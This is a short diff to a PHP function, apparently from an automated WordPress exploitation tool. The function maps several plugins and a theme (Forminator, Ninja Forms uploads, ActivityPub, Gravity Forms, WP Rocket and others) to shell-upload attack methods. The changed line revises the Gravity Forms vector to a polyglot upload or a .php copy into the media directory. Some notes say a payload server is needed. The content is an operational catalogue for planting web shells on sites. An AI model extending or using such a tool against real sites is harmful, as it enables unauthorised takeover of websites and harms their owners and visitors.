@@ -38,7 +38,7 @@ function auto_vector_map() {
         'forminator'           => ['kind' => 'shell', 'method' => 'forged Select upload -> shell'],
         'ninja-forms-uploads'  => ['kind' => 'shell', 'method' => 'temp-name traversal upload -> shell'],
         'activitypub'          => ['kind' => 'shell', 'method' => 'emoji cache upload -> shell (butuh payload server)'],
-        'gravityforms'         => ['kind' => 'shell', 'method' => 'form upload -> polyglot/php'],
+        'gravityforms'         => ['kind' => 'shell', 'method' => 'form upload polyglot / copy_post_image .php -> media dir'],
         'wp-rocket'            => ['kind' => 'shell', 'method' => 'beacon font Host Fonts Locally -> shell (butuh payload TLS server)'],
         'locateandfilter'      => ['kind' => 'shell', 'method' => 'cache-preview.json include -> shell (Linux)'],
         'flozen-theme'         => ['kind' => 'shell', 'method' => 'font upload zip (wp_handle_upload + zip_packet_font) -> unzip uploads/nasa-custom-fonts -> shell'],
